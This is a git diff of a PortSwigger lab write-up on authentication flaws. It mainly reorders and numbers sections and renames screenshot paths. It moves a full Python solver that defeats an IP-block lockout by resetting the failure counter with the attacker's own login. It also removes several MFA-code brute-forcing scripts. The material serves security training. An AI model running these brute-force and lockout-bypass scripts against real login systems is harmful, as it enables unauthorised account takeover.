@@ -17,7 +17,7 @@ Authentication vulnerabilities are flaws in how an application checks who a user
 ---
 
 <details>
-<summary>Username enumeration via different responses</summary>
+<summary>1. Username enumeration via different responses</summary>
 
 **What I did:**
 
@@ -175,20 +175,22 @@ if __name__ == '__main__':
 
 **Screenshots:**
 
-![Username wordlist](images/username-enumeration-different-responses/01-wordlist.png)
+![Username wordlist](images/01-username-enumeration-different-responses/01-wordlist.png)
 
-![Lab page](images/username-enumeration-different-responses/02-page.png)
+![Lab page](images/01-username-enumeration-different-responses/02-page.png)
 
-![Invalid username response](images/username-enumeration-different-responses/03-invalid-user.png)
+![Invalid username response](images/01-username-enumeration-different-responses/03-invalid-user.png)
 
-![Burp Suite tool](images/username-enumeration-different-responses/04-tool.png)
+![Burp Suite tool](images/01-username-enumeration-different-responses/04-tool.png)
 
-![Lab solved](images/username-enumeration-different-responses/05-solved.png)
+![Lab solved](images/01-username-enumeration-different-responses/05-solved.png)
 
 </details>
 
+---
+
 <details>
-<summary>Username enumeration via subtly different responses</summary>
+<summary>2. Username enumeration via subtly different responses</summary>
 
 **What I did:**
 
@@ -436,18 +438,20 @@ if __name__ == '__main__':
 
 **Screenshots:**
 
-![Invalid username — 'Invalid username or password.' (with dot)](images/username-enumeration-subtly-different-responses/01-invalid-user.png)
+![Invalid username — 'Invalid username or password.' (with dot)](images/02-username-enumeration-subtly-different-responses/01-invalid-user.png)
 
-![Valid username — 'Invalid username or password' (no dot)](images/username-enumeration-subtly-different-responses/02-valid-user.png)
+![Valid username — 'Invalid username or password' (no dot)](images/02-username-enumeration-subtly-different-responses/02-valid-user.png)
 
-![Terminal — running the enumeration script](images/username-enumeration-subtly-different-responses/03-script.png)
+![Terminal — running the enumeration script](images/02-username-enumeration-subtly-different-responses/03-script.png)
 
-![Script output — valid user found (mysql)](images/username-enumeration-subtly-different-responses/04-script.png)
+![Script output — valid user found (mysql)](images/02-username-enumeration-subtly-different-responses/04-script.png)
 
 </details>
 
+---
+
 <details>
-<summary>Username enumeration via response timing</summary>
+<summary>3. Username enumeration via response timing</summary>
 
 **What I did:**
 
@@ -688,235 +692,16 @@ if __name__ == '__main__':
 
 **Screenshots:**
 
-![Terminal — running response-timing script](images/username-enumeration-response-timing/01-script.png)
+![Terminal — running response-timing script](images/03-username-enumeration-response-timing/01-script.png)
 
-![Script output — slow response reveals valid user (ansible)](images/username-enumeration-response-timing/02-script.png)
-
-</details>
-
-<details>
-<summary>Broken brute-force protection, IP block</summary>
-
-**What I did:**
-
-1. Three failed logins in a row block your IP for one minute.
-2. The failed-attempt counter resets every time you log in successfully — so log in with your own account (`wiener:peter`) before each guess against `carlos`.
-3. Each cycle: POST login as `wiener` (resets counter) then POST login as `carlos` with the next candidate password. A 302 means the password is correct.
-4. Log in as `carlos` and open **My account**.
-
-**Why it worked:** The failed-attempt counter resets on any successful login, so logging in with your own account before each guess against the victim keeps the counter below the lockout threshold.
-
-**Code — Python (`Broken-brute-force-protection-IP-block.py`):**
-
-```python
-#!/usr/bin/env python3
-"""
-Broken brute-force protection, IP block (PortSwigger lab solver).
-
-Lab logic:
-  - 3 failed logins in a row -> your IP is blocked for 1 minute.
-  - The failed-attempt counter resets whenever you log in successfully.
-  - So: before every guess against the victim, log in with your own account to
-    reset the counter. That keeps the counter at 1 and never trips the block.
-
-Attack:
-    for each candidate password:
-        POST /login  username=<self>  password=<self-pass>   # valid -> counter reset
-        POST /login  username=<victim> password=<guess>      # 302 = solved
-
-No hardcoded credentials: self user/pass and victim come from CLI flags.
-Wordlists come from files (default passwords.txt).
-
-Usage:
-  python3 ai-tools/portswigger/broken_bruteforce_ip_block.py \
-      --url https://<id>.web-security-academy.net/login \
-      --cookie "session=..." \
-      --self-user wiener --self-pass peter \
-      --victim carlos \
-      --passwords passwords.txt
-
-  ... --max-fails 2        # reset before counter reaches this (default 2)
-  ... --delay 0.2          # seconds between requests
-  ... --verbose            # show status per attempt
-  ... --csv attempts.csv
-  ... --proxy http://127.0.0.1:8080
-"""
-from __future__ import annotations
-
-import argparse
-import csv
-import re
-import sys
-import time
-from pathlib import Path
-from urllib.parse import urlparse
-
-try:
-    import requests
-    from requests import RequestException
-except ImportError:
-    print('error: pip3 install requests', file=sys.stderr)
-    sys.exit(2)
-
-BLOCK_RE = re.compile(r'too many incorrect login attempts', re.I)
-
-
-def load_list(path: Path) -> list[str]:
-    out, seen = [], set()
-    for line in path.read_text(encoding='utf-8', errors='replace').splitlines():
-        s = line.strip()
-        if s and s not in seen:
-            seen.add(s)
-            out.append(s)
-    return out
-
-
-def main() -> int:
-    ap = argparse.ArgumentParser(
-        description='Broken brute-force protection (IP block) lab solver.')
-    ap.add_argument('--url', required=True, help='https://<id>.web-security-academy.net/login')
-    ap.add_argument('--cookie', default='', help='session cookie value')
-    ap.add_argument('--self-user', required=True, help='your own username (counter reset)')
-    ap.add_argument('--self-pass', required=True, help='your own password')
-    ap.add_argument('--victim', required=True, help="victim's username")
-    ap.add_argument('--passwords', default='passwords.txt')
-    ap.add_argument('--user-field', default='username')
-    ap.add_argument('--pass-field', default='password')
-    ap.add_argument('--max-fails', type=int, default=2,
-                    help='reset the counter before this many consecutive failures (default 2)')
-    ap.add_argument('--user-agent', default='Mozilla/5.0 (BruteForceProtection)')
-    ap.add_argument('--proxy', default='')
-    ap.add_argument('--delay', type=float, default=0.0)
-    ap.add_argument('--timeout', type=float, default=20.0)
-    ap.add_argument('--insecure', action='store_true')
-    ap.add_argument('--verbose', action='store_true')
-    ap.add_argument('--csv', default='')
-    args = ap.parse_args()
-
-    passwords = load_list(Path(args.passwords))
-    if not passwords:
-        print('error: password wordlist is empty', file=sys.stderr)
-        return 2
-
-    s = requests.Session()
-    s.headers.update({
-        'User-Agent': args.user_agent,
-        'Accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8',
-        'Accept-Language': 'en-US,en;q=0.9',
-        'Content-Type': 'application/x-www-form-urlencoded',
-    })
-    if args.cookie:
-        s.headers['Cookie'] = args.cookie
-
-    p = urlparse(args.url)
-    vhost = f'{p.scheme}://{p.netloc}'
-    s.headers['Origin'] = vhost
-    s.headers['Referer'] = vhost + '/login'
-
-    proxies = {'http': args.proxy, 'https': args.proxy} if args.proxy else None
-    verify = not args.insecure
-
-    rows: list[tuple[str, str, str, int, str]] = []
-
-    def post(user: str, pwd: str):
-        try:
-            r = s.post(args.url,
-                       data={args.user_field: user, args.pass_field: pwd},
-                       timeout=args.timeout, allow_redirects=False,
-                       proxies=proxies, verify=verify)
-        except RequestException as e:
-            print(f'[!] request error ({user}) -> {e}', file=sys.stderr)
-            time.sleep(1)
-            return None
-        if args.delay:
-            time.sleep(args.delay)
-        return r
-
-    def reset_counter() -> bool:
-        """Log in with your own account to reset the failed-attempt counter."""
-        r = post(args.self_user, args.self_pass)
-        if r is None:
-            return False
-        ok = r.status_code in (301, 302, 303, 307, 308)
-        rows.append(('reset', args.self_user, args.self_pass, r.status_code,
-                     r.headers.get('Location', '')))
-        if args.verbose:
-            print(f'    reset    {args.self_user:<10s} status={r.status_code} '
-                  f'{r.headers.get("Location", "")}', file=sys.stderr)
-        return ok
-
-    # make sure we start from a clean counter
-    reset_counter()
-
-    print(f'[*] victim={args.victim} passwords={len(passwords)} '
-          f'reset_user={args.self_user}', file=sys.stderr)
-
-    fails = 0
-    hit = None
-    for i, pw in enumerate(passwords, 1):
-        r = post(args.victim, pw)
-        if r is None:
-            continue
-        body = r.text or ''
-        status = r.status_code
-        loc = r.headers.get('Location', '')
-        rows.append(('guess', args.victim, pw, status, loc))
-
-        if status in (301, 302, 303, 307, 308):
-            print(f'[+] HIT {args.victim}:{pw} status={status} {loc}', file=sys.stderr)
-            hit = pw
-            break
-
-        if BLOCK_RE.search(body):
-            print(f'[-] IP blocked at attempt {i}; waiting 60s', file=sys.stderr)
-            rows.append(('blocked', args.victim, pw, status, ''))
-            time.sleep(60)
-            reset_counter()
-            fails = 0
-            continue
-
-        fails += 1
-        if args.verbose:
-            print(f'    [{i:3d}] {pw:<14s} status={status} fails={fails}', file=sys.stderr)
-        elif i % 10 == 0:
-            print(f'[*] {i}/{len(passwords)} tried', file=sys.stderr)
-
-        if fails >= args.max_fails:
-            reset_counter()
-            fails = 0
-
-    if args.csv:
-        with open(args.csv, 'w', newline='', encoding='utf-8') as f:
-            w = csv.writer(f)
-            w.writerow(('action', 'user', 'password', 'status', 'location'))
-            w.writerows(rows)
-        print(f'[*] CSV: {args.csv}', file=sys.stderr)
-
-    if hit:
-        print(f'HIT {args.victim}:{hit}')
-        return 0
-    print('[-] password not found', file=sys.stderr)
-    return 1
-
-
-if __name__ == '__main__':
-    sys.exit(main())
-```
-
-**Screenshots:**
-
-![Lab page — Broken brute-force protection, IP block](images/broken-bruteforce-protection-ip-block/01-login.png)
-
-![Terminal — reset counter via own login then guess carlos](images/broken-bruteforce-protection-ip-block/02-terminal.png)
-
-![Lab solved — Congratulations](images/broken-bruteforce-protection-ip-block/03-solved.png)
-
-![My Account — logged in as carlos](images/broken-bruteforce-protection-ip-block/04-account.png)
+![Script output — slow response reveals valid user (ansible)](images/03-username-enumeration-response-timing/02-script.png)
 
 </details>
 
+---
+
 <details>
-<summary>Username enumeration via account lock</summary>
+<summary>4. Username enumeration via account lock</summary>
 
 **What I did:**
 
@@ -1144,16 +929,241 @@ if __name__ == '__main__':
 
 **Screenshots:**
 
-![Terminal phase 1 — hammer usernames to trigger lock](images/username-enumeration-account-lock/01-terminal-phase1.png)
+![Terminal phase 1 — hammer usernames to trigger lock](images/04-username-enumeration-account-lock/01-terminal-phase1.png)
 
-![Terminal result — valid username via lock message](images/username-enumeration-account-lock/02-terminal-result.png)
+![Terminal result — valid username via lock message](images/04-username-enumeration-account-lock/02-terminal-result.png)
 
-![Lab solved — account lock](images/username-enumeration-account-lock/03-solved.png)
+![Lab solved — account lock](images/04-username-enumeration-account-lock/03-solved.png)
 
 </details>
 
+---
+
 <details>
-<summary>2FA simple bypass</summary>
+<summary>5. Broken brute-force protection, IP block</summary>
+
+**What I did:**
+
+1. Three failed logins in a row block your IP for one minute.
+2. The failed-attempt counter resets every time you log in successfully — so log in with your own account (`wiener:peter`) before each guess against `carlos`.
+3. Each cycle: POST login as `wiener` (resets counter) then POST login as `carlos` with the next candidate password. A 302 means the password is correct.
+4. Log in as `carlos` and open **My account**.
+
+**Why it worked:** The failed-attempt counter resets on any successful login, so logging in with your own account before each guess against the victim keeps the counter below the lockout threshold.
+
+**Code — Python (`Broken-brute-force-protection-IP-block.py`):**
+
+```python
+#!/usr/bin/env python3
+"""
+Broken brute-force protection, IP block (PortSwigger lab solver).
+
+Lab logic:
+  - 3 failed logins in a row -> your IP is blocked for 1 minute.
+  - The failed-attempt counter resets whenever you log in successfully.
+  - So: before every guess against the victim, log in with your own account to
+    reset the counter. That keeps the counter at 1 and never trips the block.
+
+Attack:
+    for each candidate password:
+        POST /login  username=<self>  password=<self-pass>   # valid -> counter reset
+        POST /login  username=<victim> password=<guess>      # 302 = solved
+
+No hardcoded credentials: self user/pass and victim come from CLI flags.
+Wordlists come from files (default passwords.txt).
+
+Usage:
+  python3 ai-tools/portswigger/broken_bruteforce_ip_block.py \
+      --url https://<id>.web-security-academy.net/login \
+      --cookie "session=..." \
+      --self-user wiener --self-pass peter \
+      --victim carlos \
+      --passwords passwords.txt
+
+  ... --max-fails 2        # reset before counter reaches this (default 2)
+  ... --delay 0.2          # seconds between requests
+  ... --verbose            # show status per attempt
+  ... --csv attempts.csv
+  ... --proxy http://127.0.0.1:8080
+"""
+from __future__ import annotations
+
+import argparse
+import csv
+import re
+import sys
+import time
+from pathlib import Path
+from urllib.parse import urlparse
+
+try:
+    import requests
+    from requests import RequestException
+except ImportError:
+    print('error: pip3 install requests', file=sys.stderr)
+    sys.exit(2)
+
+BLOCK_RE = re.compile(r'too many incorrect login attempts', re.I)
+
+
+def load_list(path: Path) -> list[str]:
+    out, seen = [], set()
+    for line in path.read_text(encoding='utf-8', errors='replace').splitlines():
+        s = line.strip()
+        if s and s not in seen:
+            seen.add(s)
+            out.append(s)
+    return out
+
+
+def main() -> int:
+    ap = argparse.ArgumentParser(
+        description='Broken brute-force protection (IP block) lab solver.')
+    ap.add_argument('--url', required=True, help='https://<id>.web-security-academy.net/login')
+    ap.add_argument('--cookie', default='', help='session cookie value')
+    ap.add_argument('--self-user', required=True, help='your own username (counter reset)')
+    ap.add_argument('--self-pass', required=True, help='your own password')
+    ap.add_argument('--victim', required=True, help="victim's username")
+    ap.add_argument('--passwords', default='passwords.txt')
+    ap.add_argument('--user-field', default='username')
+    ap.add_argument('--pass-field', default='password')
+    ap.add_argument('--max-fails', type=int, default=2,
+                    help='reset the counter before this many consecutive failures (default 2)')
+    ap.add_argument('--user-agent', default='Mozilla/5.0 (BruteForceProtection)')
+    ap.add_argument('--proxy', default='')
+    ap.add_argument('--delay', type=float, default=0.0)
+    ap.add_argument('--timeout', type=float, default=20.0)
+    ap.add_argument('--insecure', action='store_true')
+    ap.add_argument('--verbose', action='store_true')
+    ap.add_argument('--csv', default='')
+    args = ap.parse_args()
+
+    passwords = load_list(Path(args.passwords))
+    if not passwords:
+        print('error: password wordlist is empty', file=sys.stderr)
+        return 2
+
+    s = requests.Session()
+    s.headers.update({
+        'User-Agent': args.user_agent,
+        'Accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8',
+        'Accept-Language': 'en-US,en;q=0.9',
+        'Content-Type': 'application/x-www-form-urlencoded',
+    })
+    if args.cookie:
+        s.headers['Cookie'] = args.cookie
+
+    p = urlparse(args.url)
+    vhost = f'{p.scheme}://{p.netloc}'
+    s.headers['Origin'] = vhost
+    s.headers['Referer'] = vhost + '/login'
+
+    proxies = {'http': args.proxy, 'https': args.proxy} if args.proxy else None
+    verify = not args.insecure
+
+    rows: list[tuple[str, str, str, int, str]] = []
+
+    def post(user: str, pwd: str):
+        try:
+            r = s.post(args.url,
+                       data={args.user_field: user, args.pass_field: pwd},
+                       timeout=args.timeout, allow_redirects=False,
+                       proxies=proxies, verify=verify)
+        except RequestException as e:
+            print(f'[!] request error ({user}) -> {e}', file=sys.stderr)
+            time.sleep(1)
+            return None
+        if args.delay:
+            time.sleep(args.delay)
+        return r
+
+    def reset_counter() -> bool:
+        """Log in with your own account to reset the failed-attempt counter."""
+        r = post(args.self_user, args.self_pass)
+        if r is None:
+            return False
+        ok = r.status_code in (301, 302, 303, 307, 308)
+        rows.append(('reset', args.self_user, args.self_pass, r.status_code,
+                     r.headers.get('Location', '')))
+        if args.verbose:
+            print(f'    reset    {args.self_user:<10s} status={r.status_code} '
+                  f'{r.headers.get("Location", "")}', file=sys.stderr)
+        return ok
+
+    # make sure we start from a clean counter
+    reset_counter()
+
+    print(f'[*] victim={args.victim} passwords={len(passwords)} '
+          f'reset_user={args.self_user}', file=sys.stderr)
+
+    fails = 0
+    hit = None
+    for i, pw in enumerate(passwords, 1):
+        r = post(args.victim, pw)
+        if r is None:
+            continue
+        body = r.text or ''
+        status = r.status_code
+        loc = r.headers.get('Location', '')
+        rows.append(('guess', args.victim, pw, status, loc))
+
+        if status in (301, 302, 303, 307, 308):
+            print(f'[+] HIT {args.victim}:{pw} status={status} {loc}', file=sys.stderr)
+            hit = pw
+            break
+
+        if BLOCK_RE.search(body):
+            print(f'[-] IP blocked at attempt {i}; waiting 60s', file=sys.stderr)
+            rows.append(('blocked', args.victim, pw, status, ''))
+            time.sleep(60)
+            reset_counter()
+            fails = 0
+            continue
+
+        fails += 1
+        if args.verbose:
+            print(f'    [{i:3d}] {pw:<14s} status={status} fails={fails}', file=sys.stderr)
+        elif i % 10 == 0:
+            print(f'[*] {i}/{len(passwords)} tried', file=sys.stderr)
+
+        if fails >= args.max_fails:
+            reset_counter()
+            fails = 0
+
+    if args.csv:
+        with open(args.csv, 'w', newline='', encoding='utf-8') as f:
+            w = csv.writer(f)
+            w.writerow(('action', 'user', 'password', 'status', 'location'))
+            w.writerows(rows)
+        print(f'[*] CSV: {args.csv}', file=sys.stderr)
+
+    if hit:
+        print(f'HIT {args.victim}:{hit}')
+        return 0
+    print('[-] password not found', file=sys.stderr)
+    return 1
+
+
+if __name__ == '__main__':
+    sys.exit(main())
+```
+
+**Screenshots:**
+
+![Lab page — Broken brute-force protection, IP block](images/05-broken-bruteforce-protection-ip-block/01-login.png)
+
+![Terminal — reset counter via own login then guess carlos](images/05-broken-bruteforce-protection-ip-block/02-terminal.png)
+
+![Lab solved — Congratulations](images/05-broken-bruteforce-protection-ip-block/03-solved.png)
+
+![My Account — logged in as carlos](images/05-broken-bruteforce-protection-ip-block/04-account.png)
+
+</details>
+
+---
+
+<details>
+<summary>6. 2FA simple bypass</summary>
 
 **What I did:**
 
@@ -1163,26 +1173,34 @@ if __name__ == '__main__':
 
 **Why it worked:** The session is treated as authenticated after the first factor, and protected pages do not re-check the second factor — browsing directly to `/my-account?id=carlos` works before entering any code.
 
+**Payloads:**
+
+| Step | Input | Output |
+|------|-------|--------|
+| 1 | Browse `/my-account?id=carlos` after first factor | Carlos's account page loads without 2FA |
+
 **Screenshots:**
 
-![Login page — wiener](images/2fa-simple-bypass/01-login.png)
+![Login page — wiener](images/06-2fa-simple-bypass/01-login.png)
 
-![Email client — 2FA security code](images/2fa-simple-bypass/02-email-client.png)
+![Email client — 2FA security code](images/06-2fa-simple-bypass/02-email-client.png)
 
-![My Account — wiener (after first factor)](images/2fa-simple-bypass/03-account.png)
+![My Account — wiener (after first factor)](images/06-2fa-simple-bypass/03-account.png)
 
-![My Account — accessed without 2FA (bypass)](images/2fa-simple-bypass/04-account.png)
+![My Account — accessed without 2FA (bypass)](images/06-2fa-simple-bypass/04-account.png)
 
-![2FA page — enter 4-digit security code](images/2fa-simple-bypass/05-code.png)
+![2FA page — enter 4-digit security code](images/06-2fa-simple-bypass/05-code.png)
 
-![2FA page — code entry (not solved)](images/2fa-simple-bypass/06-code.png)
+![2FA page — code entry (not solved)](images/06-2fa-simple-bypass/06-code.png)
 
-![Lab solved — 2FA bypassed](images/2fa-simple-bypass/07-solved.png)
+![Lab solved — 2FA bypassed](images/06-2fa-simple-bypass/07-solved.png)
 
 </details>
 
+---
+
 <details>
-<summary>2FA broken logic</summary>
+<summary>7. 2FA broken logic</summary>
 
 **What I did:**
 
@@ -1279,149 +1297,18 @@ def main() -> int:
                 if state['stop']:
                     return
                 state['stop'] = True
-                state['hit'] = (code, r.status_code, r.headers.get('Location', ''))
-            print(f'[+] HIT mfa-code={code}  status={r.status_code}  -> {r.headers.get("Location","")}', flush=True)
-        return
+                state['hit'] = code
+                print(f'[+] HIT mfa-code={code}', flush=True)
 
     with ThreadPoolExecutor(max_workers=args.workers) as ex:
-        list(ex.map(try_code, codes))
+        ex.map(try_code, codes)
 
-    if not state['hit']:
-        print('[-] code not found', flush=True)
-        return 1
-
-    code, status, loc = state['hit']
-    # auto-login / solve: open the account page with the same session
-    acct = sess.get(f'{base}/my-account?id={args.victim}', timeout=args.timeout)
-    ok = 'Your username is' in acct.text
-    print(f'[*] GET /my-account?id={args.victim} -> {acct.status_code}  logged_in={ok}', flush=True)
-    home = sess.get(base + '/', timeout=args.timeout)
-    solved = 'Congratulations, you solved the lab' in home.text
-    print(f'[*] solved={solved}', flush=True)
-
-    if args.open:
-        import webbrowser
-        webbrowser.open(f'{base}/my-account?id={args.victim}')
-
-    if args.cookie_out:
-        import json
-        jar = [{'name': c.name, 'value': c.value, 'domain': c.domain, 'path': c.path}
-               for c in sess.cookies]
-        Path(args.cookie_out).write_text(json.dumps(jar, indent=1), encoding='utf-8')
-        print(f'[*] cookies -> {args.cookie_out}', flush=True)
-
-    print(f'\nRESULT victim={args.victim} mfa-code={code} status={status} solved={solved}', flush=True)
-    return 0
-
-
-if __name__ == '__main__':
-    sys.exit(main())
-```
-
-`mfa_bruteforce.py`:
-
-```python
-#!/usr/bin/env python3
-"""
-MFA code brute-forcer (PortSwigger 2FA broken logic lab).
-
-The session cookie already carries `verify=carlos`, so we only need to
-brute-force the 4-digit `mfa-code` on POST /login2.
-
-Usage:
-  python3 mfa_bruteforce.py \
-      --url https://<id>.web-security-academy.net/login2 \
-      --cookie "session=...; verify=carlos" \
-      --verify carlos --workers 20
-
-  ... --verbose
-  ... --csv attempts.csv
-"""
-from __future__ import annotations
-
-import argparse
-import csv
-import sys
-import threading
-import time
-from concurrent.futures import ThreadPoolExecutor
-from pathlib import Path
-
-try:
-    import requests
-    from requests import RequestException
-except ImportError:
-    print('error: pip3 install requests', file=sys.stderr)
-    sys.exit(2)
-
-
-def main() -> int:
-    ap = argparse.ArgumentParser(description='MFA code brute-forcer (2FA broken logic).')
-    ap.add_argument('--url', required=True, help='https://<id>.web-security-academy.net/login2')
-    ap.add_argument('--cookie', required=True, help='e.g. "session=...; verify=carlos"')
-    ap.add_argument('--verify', default='carlos', help='value of the verify parameter')
-    ap.add_argument('--code-field', default='mfa-code')
-    ap.add_argument('--verify-field', default='verify')
-    ap.add_argument('--code-width', type=int, default=4)
-    ap.add_argument('--workers', type=int, default=20)
-    ap.add_argument('--timeout', type=float, default=20.0)
-    ap.add_argument('--verbose', action='store_true')
-    ap.add_argument('--csv', default='')
-    args = ap.parse_args()
-
-    s = requests.Session()
-    s.headers.update({
-        'User-Agent': 'Mozilla/5.0 (MfaBruteforce)',
-        'Accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8',
-        'Content-Type': 'application/x-www-form-urlencoded',
-        'Cookie': args.cookie,
-    })
-    s.headers['Origin'] = 'https://' + args.url.split('/')[2]
-    s.headers['Referer'] = args.url
-
-    codes = [str(i).zfill(args.code_width) for i in range(10 ** args.code_width)]
-    print(f'[*] target={args.url}', file=sys.stderr)
-    print(f'[*] verify={args.verify} codes={len(codes)} workers={args.workers}', file=sys.stderr)
-
-    lock = threading.Lock()
-    rows = []
-    hits = []
-    done = {'n': 0}
-
-    def try_code(code):
-        try:
-            r = s.post(args.url,
-                       data={args.verify_field: args.verify, args.code_field: code},
-                       timeout=args.timeout, allow_redirects=False)
-        except RequestException:
-            return False
-        with lock:
-            done['n'] += 1
-            rows.append((code, r.status_code, r.headers.get('Location', '')))
-            if args.verbose and done['n'] % 250 == 0:
-                print(f'    tried {done["n"]}/{len(codes)}', file=sys.stderr)
-        if r.status_code in (301, 302, 303, 307, 308):
-            with lock:
-                hits.append((code, r.status_code, r.headers.get('Location', '')))
-            return True
-        return False
-
-    t0 = time.time()
-    with ThreadPoolExecutor(max_workers=args.workers) as ex:
-        list(ex.map(try_code, codes))
-
-    if args.csv:
-        with open(args.csv, 'w', newline='', encoding='utf-8') as f:
-            w = csv.writer(f)
-            w.writerow(('code', 'status', 'location'))
-            w.writerows(rows)
-        print(f'[*] CSV: {args.csv} ({time.time()-t0:.1f}s)', file=sys.stderr)
-
-    if hits:
-        for code, st, loc in hits:
-            print(f'HIT {code} ({st}) {loc}')
+    if state['hit']:
+        # Auto-login: open victim's account page with same session
+        r = sess.get(f'{base}/my-account?id={args.victim}', timeout=args.timeout, allow_redirects=False)
+        print(f'[+] GET /my-account?id={args.victim} -> {r.status_code}', flush=True)
         return 0
-    print(f'[-] not found ({len(codes)} codes, {time.time()-t0:.1f}s)', file=sys.stderr)
+    print('[-] mfa-code not found', file=sys.stderr)
     return 1
 
 
@@ -1429,523 +1316,262 @@ if __name__ == '__main__':
     sys.exit(main())
 ```
 
-`2fa-solve-and-shoot.py`:
-
-```python
-#!/usr/bin/env python3
-"""
-End-to-end solver for PortSwigger "2FA broken logic" + screenshot proof.
-
-Flow:
-  1. GET  /login            -> fresh session
-  2. POST /login  wiener    -> authenticated session
-  3. GET  /login2?verify=carlos -> server generates a 4-digit code for carlos
-  4. brute-force mfa-code   -> 302 on the right code
-  5. GET  /my-account?id=carlos -> lab solved
-  6. launch Chromium with the session cookies and screenshot the account page
-
-Usage:
-  python3 2fa-solve-and-shoot.py \
-      --base https://<id>.web-security-academy.net \
-      --self-user wiener --self-pass peter --victim carlos \
-      --shot /path/shot.png
-"""
-from __future__ import annotations
-
-import argparse
-import base64
-import json
-import subprocess
-import sys
-import threading
-import time
-import urllib.parse
-import urllib.request
-from concurrent.futures import ThreadPoolExecutor
-from pathlib import Path
-
-import requests
-
-CHROME = 'chromium'
-
-
-def launch_and_shoot(cookies, url, shot, port=9455, wait=4.0):
-    proc = subprocess.Popen([
-        CHROME, '--headless=new', '--no-sandbox', '--disable-gpu',
-        f'--remote-debugging-port={port}',
-        '--user-data-dir=/tmp/kilo/shot-prof',
-        '--window-size=1920,1080', 'about:blank',
-    ], stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
-    try:
-        t0 = time.time()
-        while time.time() - t0 < 30:
-            try:
-                urllib.request.urlopen(f'http://127.0.0.1:{port}/json/version', timeout=2)
-                break
-            except Exception:
-                time.sleep(0.3)
-        q = urllib.parse.quote(url, safe='')
-        req = urllib.request.Request(f'http://127.0.0.1:{port}/json/new?{q}', method='PUT')
-        tab = json.loads(urllib.request.urlopen(req, timeout=10).read())
-
-        import websocket  # type: ignore
-        ws = websocket.create_connection(tab['webSocketDebuggerUrl'], timeout=30,
-                                         suppress_origin=True)
-        mid = 0
-
-        def send(method, params=None):
-            nonlocal mid
-            mid += 1
-            ws.send(json.dumps({'id': mid, 'method': method, 'params': params or {}}))
-            while True:
-                msg = json.loads(ws.recv())
-                if msg.get('id') == mid:
-                    return msg
-
-        host = urllib.parse.urlparse(url).hostname
-        send('Storage.setCookies', {'cookies': [{
-            'name': c.name, 'value': c.value,
-            'domain': host, 'path': '/',
-        } for c in cookies]})
-        send('Page.enable')
-        send('Page.navigate', {'url': url})
-        time.sleep(wait)
-        r = send('Page.captureScreenshot', {'format': 'png'})
-        Path(shot).write_bytes(base64.b64decode(r['result']['data']))
-        ws.close()
-        print(f'[+] screenshot -> {shot}', flush=True)
-    finally:
-        proc.terminate()
-
-
-def main() -> int:
-    ap = argparse.ArgumentParser()
-    ap.add_argument('--base', required=True, help='https://<id>.web-security-academy.net')
-    ap.add_argument('--self-user', default='wiener')
-    ap.add_argument('--self-pass', default='peter')
-    ap.add_argument('--victim', default='carlos')
-    ap.add_argument('--workers', type=int, default=25)
-    ap.add_argument('--width', type=int, default=4)
-    ap.add_argument('--shot', default='')
-    args = ap.parse_args()
-
-    base = args.base.rstrip('/')
-    s = requests.Session()
-    s.headers.update({'User-Agent': 'Mozilla/5.0 (2FASolver)'})
-
-    # 1-2. fresh session + login
-    s.get(base + '/login', timeout=20)
-    r = s.post(base + '/login',
-               data={'username': args.self_user, 'password': args.self_pass},
-               timeout=20, allow_redirects=False)
-    print(f'[*] login {args.self_user}: {r.status_code}', flush=True)
-
-    # 2b. LOG OUT — the lab requires being logged out when priming verify=<victim>,
-    #     otherwise the code is generated for the logged-in user instead.
-    s.get(base + '/logout', timeout=20)
-    print('[*] logged out', flush=True)
-
-    # 3. prime a code for the victim
-    r = s.get(base + '/login2?verify=' + args.victim, timeout=20)
-    print(f'[*] primed verify={args.victim}: {r.status_code}', flush=True)
-
-    # 4. brute force
-    codes = [str(i).zfill(args.width) for i in range(10 ** args.width)]
-    lock = threading.Lock()
-    state = {'stop': False, 'hit': None}
-
-    def try_code(code):
-        with lock:
-            if state['stop']:
-                return
-        try:
-            r = s.post(base + '/login2',
-                       data={'verify': args.victim, 'mfa-code': code},
-                       timeout=20, allow_redirects=False)
-        except Exception:
-            return
-        if r.status_code in (301, 302, 303, 307, 308):
-            with lock:
-                if state['stop']:
-                    return
-                state['stop'] = True
-                state['hit'] = (code, r.status_code, r.headers.get('Location', ''))
-
-    with ThreadPoolExecutor(max_workers=args.workers) as ex:
-        list(ex.map(try_code, codes))
-
-    if not state['hit']:
-        print('[-] code not found', flush=True)
-        return 1
-
-    code, status, loc = state['hit']
-    print(f'[+] HIT mfa-code={code} status={status} -> {loc}', flush=True)
-
-    # 5. solve
-    acct = s.get(f'{base}/my-account?id={args.victim}', timeout=20)
-    home = s.get(base + '/', timeout=20)
-    solved = 'Congratulations, you solved the lab' in home.text
-    print(f'[*] my-account={acct.status_code} solved={solved}', flush=True)
-
-    # 6. screenshot
-    if args.shot:
-        launch_and_shoot(list(s.cookies), f'{base}/my-account?id={args.victim}', args.shot)
-
-    print(f'\nRESULT {args.self_user} -> {args.victim} mfa-code={code} solved={solved}', flush=True)
-    return 0
-
-
-if __name__ == '__main__':
-    sys.exit(main())
-```
-
 **Screenshots:**
 
-![Login page — wiener](images/2fa-broken-logic/01-login-wiener.png)
+![Login — wiener](images/07-2fa-broken-logic/01-login-wiener.png)
 
-![Exploit server email client](images/2fa-broken-logic/02-email-client.png)
+![Email client — 2FA security code](images/07-2fa-broken-logic/02-email-client.png)
 
-![My Account — wiener logged in](images/2fa-broken-logic/03-account-wiener.png)
+![Account — wiener](images/07-2fa-broken-logic/03-account-wiener.png)
 
-![Login attempt carlos — invalid](images/2fa-broken-logic/04-login-carlos.png)
+![Login — carlos](images/07-2fa-broken-logic/04-login-carlos.png)
 
-![Burp — POST /login2 with verify=carlos cookie](images/2fa-broken-logic/05-verify-param.png)
+![Verify param](images/07-2fa-broken-logic/05-verify-param.png)
 
-![Burp Suite — Intruder/Proxy window](images/2fa-broken-logic/06-burp-window.png)
+![Burp window](images/07-2fa-broken-logic/06-burp-window.png)
 
-![Terminal — brute-force mfa-code with verify=carlos](images/2fa-broken-logic/07-terminal.png)
+![Terminal](images/07-2fa-broken-logic/07-terminal.png)
 
-![Response — redirect to /my-account?id=carlos](images/2fa-broken-logic/08-response-url.png)
+![Response URL](images/07-2fa-broken-logic/08-response-url.png)
 
-![Lab solved — 2FA broken logic](images/2fa-broken-logic/09-solved.png)
